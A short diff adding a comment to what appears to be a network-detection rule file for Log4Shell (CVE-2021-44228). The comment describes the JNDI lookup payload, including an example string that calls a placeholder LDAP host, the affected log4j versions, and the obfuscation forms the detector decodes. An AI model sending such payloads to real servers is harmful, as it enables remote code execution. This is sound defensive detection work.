@@ -1,4 +1,7 @@
 <beginning>
+<!-- Attack: Log4Shell (CVE-2021-44228): the client puts a Log4j lookup such as ${jndi:ldap://host/x} in a field the server logs (URI, a header, the body), and a vulnerable log4j-core 2.0-beta9 to 2.15.0 resolves it, contacts the attacker's LDAP or RMI server and loads remote code.
+     Signal: one cleartext TCP segment, any port, either direction (the rule does not check it; the attack travels client to server), whose payload (or the base64 value of an Authorization: Basic header) holds ${jndi:SCHEME:// (ldap, ldaps, rmi, dns, iiop, http, https, corba, nis, nds) once %XX is decoded once, case is folded and ${lower:x}, ${upper:x}, ${key:-x} lookups are resolved; distinctive because ordinary traffic has no reason to carry a JNDI lookup to a remote naming service, and template text such as ${user} or ${env:HOME} does not resolve to one.
+     Sources: https://www.cve.org/CVERecord?id=CVE-2021-44228; https://github.com/nhnghia/log4shell-pcaps -->
 <!-- Property 230: Log4Shell (CVE-2021-44228) JNDI lookup injected in a TCP payload (HTTP URI/headers, any port).
      Sources: https://www.cve.org/CVERecord?id=CVE-2021-44228 ,
               https://github.com/nhnghia/log4shell-pcaps (evasion table EV0-EV8, ldap/rmi pcaps).
